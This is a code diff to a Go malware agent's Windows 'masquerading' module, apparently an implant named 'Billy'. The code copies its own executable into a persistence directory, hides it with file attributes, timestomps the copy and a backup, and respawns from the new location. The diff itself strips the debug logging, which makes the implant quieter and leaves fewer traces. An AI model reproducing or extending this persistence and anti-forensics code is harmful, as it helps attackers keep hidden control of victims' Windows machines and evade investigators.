@@ -4,7 +4,6 @@
 package masquerading
 
 import (
-	"Billy/agent/internal/logger"
 	"Billy/pkg/constants"
 	"fmt"
 	"os"
@@ -24,8 +23,6 @@ func newMasquerading() Masquerading {
 }
 
 func (m *windowsMasquerading) MigrateAndHide(originalPath string) error {
-	logger.Info("[*] Stage 2: Migrating to persistent location (Windows)")
-
 	persistDir := constants.PersistenceDir_Windows
 	if err := os.MkdirAll(persistDir, 0700); err != nil {
 
@@ -39,7 +36,6 @@ func (m *windowsMasquerading) MigrateAndHide(originalPath string) error {
 	if err != nil {
 		return fmt.Errorf("cannot read self: %w", err)
 	}
-	logger.Info(fmt.Sprintf("[DEBUG] Read %d bytes from %s\n", len(selfData), originalPath))
 
 	tempPath := filepath.Join(persistDir, constants.PersistenceName_Windows+".tmp")
 	if err := os.WriteFile(tempPath, selfData, 0755); err != nil {
@@ -63,7 +59,6 @@ func (m *windowsMasquerading) MigrateAndHide(originalPath string) error {
 	if info.Size() == 0 {
 		return fmt.Errorf("final file is empty")
 	}
-	logger.Info(fmt.Sprintf("[DEBUG] Final file size: %d bytes\n", info.Size()))
 
 	m.setFileAttributes(finalPath)
 	m.timestomp(finalPath)
@@ -74,10 +69,6 @@ func (m *windowsMasquerading) MigrateAndHide(originalPath string) error {
 	os.WriteFile(backupPath, selfData, 0755)
 	m.setFileAttributes(backupPath)
 	m.timestomp(backupPath)
-
-	logger.Info(fmt.Sprintf("[+] Copied to: %s\n", finalPath))
-	logger.Info(fmt.Sprintf("[+] Backup at: %s\n", backupPath))
-	logger.Info("[*] Respawning from new location...")
 
 	cmd := exec.Command(finalPath)
 	cmd.SysProcAttr = &windows.SysProcAttr{
